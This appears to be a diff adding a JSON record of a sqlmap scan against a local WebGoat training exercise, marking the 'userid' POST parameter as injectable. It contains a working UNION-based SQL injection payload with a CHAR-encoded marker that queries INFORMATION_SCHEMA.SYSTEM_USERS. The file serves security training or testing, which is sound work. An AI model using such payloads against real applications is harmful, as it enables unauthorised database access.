@@ -1,0 +1,16 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:8080/WebGoat/SqlInjection/assignment5b",
+  "param": "userid",
+  "method": "POST",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 1,
+  "risk": 1,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 30 HTTP(s) requests:",
+  "payloads": [
+    "Type: UNION query",
+    "Payload: login_count=1&userid=1 UNION ALL SELECT NULL,NULL,NULL,CHAR(113)||CHAR(98)||CHAR(122)||CHAR(122)||CHAR(113)||CHAR(109)||CHAR(78)||CHAR(105)||CHAR(113)||CHAR(110)||CHAR(88)||CHAR(73)||CHAR(105)||CHAR(85)||CHAR(105)||CHAR(85)||CHAR(76)||CHAR(68)||CHAR(119)||CHAR(104)||CHAR(67)||CHAR(86)||CHAR(100)||CHAR(72)||CHAR(67)||CHAR(72)||CHAR(78)||CHAR(111)||CHAR(116)||CHAR(120)||CHAR(108)||CHAR(115)||CHAR(97)||CHAR(115)||CHAR(78)||CHAR(78)||CHAR(79)||CHAR(115)||CHAR(120)||CHAR(85)||CHAR(113)||CHAR(118)||CHAR(68)||CHAR(89)||CHAR(81)||CHAR(113)||CHAR(107)||CHAR(122)||CHAR(122)||CHAR(113),NULL,NULL,NULL FROM INFORMATION_SCHEMA.SYSTEM_USERS-- TaYO"
+  ]
+}
